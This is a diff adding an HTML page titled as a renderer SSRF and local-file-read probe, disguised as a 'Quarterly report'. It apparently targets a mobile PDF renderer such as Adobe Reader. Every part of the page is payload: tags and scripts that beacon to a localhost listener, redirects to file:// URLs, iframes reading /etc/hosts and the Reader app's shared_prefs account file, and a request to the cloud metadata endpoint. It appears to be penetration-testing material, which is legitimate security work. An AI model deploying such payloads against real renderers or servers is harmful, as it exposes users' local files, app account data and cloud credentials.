@@ -1,0 +1,37 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>Renderer SSRF/LFR Probe</title></head>
+<body>
+<h1>Quarterly report</h1>
+<p>RENDER_MARKER_9f3a2b7c (page itself rendered)</p>
+
+<!-- HTTP loopback SSRF probes (on-device renderer -> adb-reverse -> host beacon) -->
+<img src="http://localhost:18765/p-img-localhost" width="8" height="8">
+<img src="http://127.0.0.1:18765/p-img-127" width="8" height="8">
+<div style="background-image:url('http://localhost:18765/p-css-bg');width:8px;height:8px"></div>
+<iframe src="http://localhost:18765/p-iframe-http" width="8" height="8"></iframe>
+
+<!-- JS-executed fetch/XHR (does the renderer run page JS?) -->
+<script>
+  try { fetch('http://localhost:18765/p-fetch-js').catch(function(){}); } catch(e){}
+  try { var x=new XMLHttpRequest(); x.open('GET','http://localhost:18765/p-xhr-js'); x.send(); } catch(e){}
+  try { new Image().src='http://localhost:18765/p-img-js-'+Date.now(); } catch(e){}
+</script>
+
+<!-- Redirect probes: initial URL is https/http, redirects to file:// and internal -->
+<img src="http://localhost:18765/redir?to=file:///sdcard/Download/ssrf_canary.txt" width="8" height="8">
+<iframe src="http://localhost:18765/redir?to=http://127.0.0.1:18765/p-after-redirect-internal" width="8" height="8"></iframe>
+
+<!-- file:// LFR probes (render into the PDF if the WebView allows https->file subresources) -->
+<p>FILE-IMG:<img src="file:///sdcard/Download/ssrf_canary.txt" width="8" height="8"></p>
+<p>FILE-IFRAME-HTML:</p>
+<iframe src="file:///sdcard/Download/ssrf_canary.html" width="300" height="60"></iframe>
+<p>FILE-IFRAME-HOSTS:</p>
+<iframe src="file:///etc/hosts" width="300" height="60"></iframe>
+<p>FILE-IFRAME-APPPREFS:</p>
+<iframe src="file:///data/data/com.adobe.reader/shared_prefs/com.adobe.reader.account_type.xml" width="300" height="60"></iframe>
+
+<!-- cloud-metadata SSRF (only reachable/relevant if the renderer runs server-side) -->
+<img src="http://169.254.169.254/latest/meta-data/" width="8" height="8">
+</body>
+</html>
